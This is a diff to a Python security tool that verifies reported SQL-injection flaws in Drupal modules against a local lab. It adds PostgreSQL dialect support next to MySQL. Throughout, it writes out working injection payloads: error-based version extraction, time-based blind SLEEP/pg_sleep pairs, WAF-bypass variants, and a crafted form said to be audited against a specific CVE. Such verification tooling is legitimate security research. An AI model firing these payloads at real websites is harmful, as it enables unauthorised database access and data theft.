@@ -1128,6 +1128,32 @@ def verify_drupal_command_injection(
         lab.teardown()
 
 
+def _sqli_dialect(db_backend: str) -> dict:
+    """Backend-aware SQLi dialect primitives for verify_drupal_sqli (generic helper, not tied to
+    one CVE -- reusable from any future caller/engine that needs the same MySQL-vs-PostgreSQL
+    split). MySQL and PostgreSQL diverge on: comment syntax (Postgres has no '#' line comment),
+    error-based extraction primitives (extractvalue/updatexml don't exist in Postgres; the
+    cross-engine equivalent is a CAST error -- Postgres's error message echoes back the exact
+    string it failed to cast, the same value-leak primitive as MySQL's extractvalue/updatexml
+    XPath trick), the time-based sleep function name (SLEEP vs pg_sleep), and the version string
+    shape (MySQL "X.Y.Z" vs PostgreSQL "PostgreSQL X.Y ..."). Found auditing CVE-2026-9082
+    (Drupal core SA-CORE-2026-004): the vulnerable EntityQuery condition handler is reachable
+    only when the site runs PostgreSQL -- against the default MySQL lab that code path is never
+    hit, so no MySQL-shaped payload could ever confirm it no matter how real the injection is.
+    Before this helper existed, db_backend="postgres" only changed which DB engine
+    _bootstrap_drupal_lab started; the 4 SQLi techniques still only ever sent MySQL syntax."""
+    is_pg = (db_backend or "mysql").lower() in ("postgres", "postgresql", "pgsql")
+    return {
+        "is_pg": is_pg,
+        "version_re": r"PostgreSQL\s+[\d.]+" if is_pg else r"\b\d\.\d{1,2}\.\d{1,3}\b",
+        "error_fns": (("cast((select version()) as int)",) if is_pg else
+                      ("extractvalue(1,concat(0x7e,version()))",
+                       "updatexml(1,concat(0x7e,version()),1)")),
+        "sleep_fn": "pg_sleep" if is_pg else "SLEEP",
+        "comments": ["-- -"] if is_pg else ["-- -", "#"],
+    }
+
+
 def verify_drupal_sqli(
     module_source_dir: str, slug: str, endpoint: str, http_method: str,
     parameters, sqli_param_hint: str = "",
@@ -1137,13 +1163,21 @@ def verify_drupal_sqli(
 ) -> WpVerifyResult:
     """Cuarta clase de Drupal ("poco a poco"): equivalente a verify_wordpress_sqli. Mismas TRES
     tecnicas, de mas a menos dura (ver la version de WordPress para el razonamiento completo):
-    1) error-based (extractvalue/updatexml) en varios contextos de comillas/comentario.
-    2) UNION-based (fuerza bruta de columnas) si error-based no filtro nada.
-    3) boolean-blind diferencial, y 4) time-based blind (SLEEP) como ultimo recurso.
-    El laboratorio de Drupal usa el mismo motor MySQL que el de WordPress, asi que la logica de
-    deteccion es identica -- Drupal tambien soporta PostgreSQL/SQLite, pero esta version del
-    laboratorio instala siempre contra MySQL (ver _bootstrap_drupal_lab), igual que el de
-    WordPress.
+    1) error-based (extractvalue/updatexml en MySQL, CAST en PostgreSQL) en varios contextos de
+    comillas/comentario. 2) UNION-based (fuerza bruta de columnas) si error-based no filtro nada.
+    3) boolean-blind diferencial, y 4) time-based blind (SLEEP/pg_sleep) como ultimo recurso.
+    `db_backend` ("mysql" por defecto, o "postgres"/"postgresql"/"pgsql") selecciona TANTO el
+    motor que `_bootstrap_drupal_lab` levanta como el dialecto SQL de las 4 tecnicas de arriba --
+    algunos CVEs reales de Drupal solo son alcanzables cuando el sitio corre PostgreSQL (p.ej.
+    CVE-2026-9082 / SA-CORE-2026-004: el EntityQuery condition handler vulnerable vive en el
+    backend PostgreSQL de Drupal core; contra el lab MySQL por defecto ese codigo nunca se
+    ejecuta, asi que ningun payload -- ni siquiera uno 100% correcto -- podria confirmar nada).
+    Antes de este fix, `db_backend="postgres"` solo cambiaba el motor de BD del laboratorio; las
+    4 tecnicas seguian mandando SOLO sintaxis MySQL (extractvalue/updatexml/SLEEP, que no existen
+    en Postgres), asi que el lab arrancaba bien pero la verificacion nunca podia confirmar nada
+    contra un backend Postgres real. Generalizado (no especifico de un CVE): ambos backends usan
+    exactamente el mismo flujo de 4 tecnicas, solo con las primitivas (`_error_fns`, `_sleep_fn`,
+    `_version_re`, comentarios) resueltas por `_is_pg` al principio de la funcion.
 
     `json_key_envelope` (opcional): forma REAL encontrada auditando CVE-2026-15081 /
     SA-CONTRIB-2026-072 (modulo contrib Location Selector, filtro de Views
@@ -1269,9 +1303,14 @@ def verify_drupal_sqli(
                                "caption_es": f"Petición de control SQLi ({m} {endpoint}) — sin inyección, respuesta base",
                                "caption_en": f"SQLi control request ({m} {endpoint}) — no injection, baseline",
                                "url": boot.base_url + endpoint})
-        version_noise = set(re.findall(r"\b\d\.\d{1,2}\.\d{1,3}\b", base_resp.text or ""))
+        _dialect = _sqli_dialect(db_backend)
+        _is_pg = _dialect["is_pg"]
+        _version_re = _dialect["version_re"]
+        _error_fns = _dialect["error_fns"]
+        _sleep_fn = _dialect["sleep_fn"]
+        version_noise = set(re.findall(_version_re, base_resp.text or ""))
         contexts = ["'", '"', "", "')", '")']
-        comments = ["-- -", "#"]
+        comments = _dialect["comments"]
 
         def _waf_expand_sqli_payloads(orig: str, fn: str, ctx: str, cm: str) -> list:
             """WAF-bypass variants of an error-based SQLi payload. Generic."""
@@ -1287,11 +1326,12 @@ def verify_drupal_sqli(
             seen = {base}
             return [v for v in variants if v not in seen and not seen.add(v)][:5]
 
-        step("probando error-based (extractvalue/updatexml) para extraer version() real...")
+        step(("probando error-based (CAST) para extraer version() real..." if _is_pg else
+              "probando error-based (extractvalue/updatexml) para extraer version() real..."))
         error_tried = []
         error_found = None
         for ctx in contexts:
-            for fn in ("extractvalue(1,concat(0x7e,version()))", "updatexml(1,concat(0x7e,version()),1)"):
+            for fn in _error_fns:
                 for cm in comments:
                     payload_val = f"{orig_value}{ctx} AND {fn}{cm}"
                     try:
@@ -1299,7 +1339,7 @@ def verify_drupal_sqli(
                     except Exception as e:
                         error_tried.append({"payload": payload_val, "error": str(e)})
                         continue
-                    new_versions = set(re.findall(r"\b\d\.\d{1,2}\.\d{1,3}\b", r.text or "")) - version_noise
+                    new_versions = set(re.findall(_version_re, r.text or "")) - version_noise
                     error_tried.append({"payload": payload_val, "status": r.status_code,
                                         "version_nueva": sorted(new_versions)})
                     if new_versions:
@@ -1316,8 +1356,7 @@ def verify_drupal_sqli(
             step("error-based estandar fallo — intentando variantes WAF-bypass...")
             waf_tried = []
             for ctx in contexts:
-                for fn in ("extractvalue(1,concat(0x7e,version()))",
-                           "updatexml(1,concat(0x7e,version()),1)"):
+                for fn in _error_fns:
                     for cm in comments:
                         for waf_p in _waf_expand_sqli_payloads(orig_value, fn, ctx, cm):
                             try:
@@ -1325,7 +1364,7 @@ def verify_drupal_sqli(
                             except Exception as e:
                                 waf_tried.append({"payload": waf_p, "error": str(e)})
                                 continue
-                            new_versions = (set(re.findall(r"\b\d\.\d{1,2}\.\d{1,3}\b", r.text or ""))
+                            new_versions = (set(re.findall(_version_re, r.text or ""))
                                             - version_noise)
                             waf_tried.append({"payload": waf_p, "status": r.status_code,
                                               "version_nueva": sorted(new_versions)})
@@ -1386,7 +1425,7 @@ def verify_drupal_sqli(
                         except Exception as e:
                             union_tried.append({"payload": payload_val, "error": str(e)})
                             continue
-                        new_versions = set(re.findall(r"\b\d\.\d{1,2}\.\d{1,3}\b", r.text or "")) - version_noise
+                        new_versions = set(re.findall(_version_re, r.text or "")) - version_noise
                         union_tried.append({"payload": payload_val, "status": r.status_code,
                                             "version_nueva": sorted(new_versions)})
                         if new_versions:
@@ -1460,11 +1499,11 @@ def verify_drupal_sqli(
             res.evidence["screenshots"] = boot.shots
             return res
 
-        step("boolean-blind no mostro diferencia; probando time-based blind (SLEEP)...")
+        step(f"boolean-blind no mostro diferencia; probando time-based blind ({_sleep_fn})...")
         timing_pairs = [
-            (f"{orig_value}' AND SLEEP(5)-- -", f"{orig_value}' AND SLEEP(0)-- -"),
-            (f"{orig_value} AND SLEEP(5)-- -", f"{orig_value} AND SLEEP(0)-- -"),
-            (f"{orig_value}' OR SLEEP(5)-- -", f"{orig_value}' OR SLEEP(0)-- -"),
+            (f"{orig_value}' AND {_sleep_fn}(5)-- -", f"{orig_value}' AND {_sleep_fn}(0)-- -"),
+            (f"{orig_value} AND {_sleep_fn}(5)-- -", f"{orig_value} AND {_sleep_fn}(0)-- -"),
+            (f"{orig_value}' OR {_sleep_fn}(5)-- -", f"{orig_value}' OR {_sleep_fn}(0)-- -"),
             # forma real auditada contra CVE-2026-15081 (location_selector <1.3.0, ver docstring
             # de json_key_envelope): aqui NO sirve un comentario de cierre -- el propio codigo
             # vulnerable antepone un '"' suelto justo despues del valor inyectado (literal de su
@@ -1474,6 +1513,9 @@ def verify_drupal_sqli(
             # funciono de verdad reabre con una comilla simple suelta al final, que absorbe ese
             # '"' suelto como contenido literal y deja que la comilla y el parentesis de cierre
             # YA FIJOS de la plantilla vuelvan a jugar su papel normal -- sin comentario alguno.
+            # Forma MySQL-especifica (auditada en vivo contra ese CVE real) -- se deja literal con
+            # SLEEP() sin generalizar a _sleep_fn porque esa forma concreta nunca se dio en
+            # Postgres; en un lab Postgres este par simplemente no coincide (coste: 1 par de mas).
             (f"{orig_value}' OR SLEEP(5) OR '", f"{orig_value}' OR SLEEP(0) OR '"),
         ]
         # Real gap encontrado auditando CVE-2026-15081 (ver json_key_envelope/timing_pairs
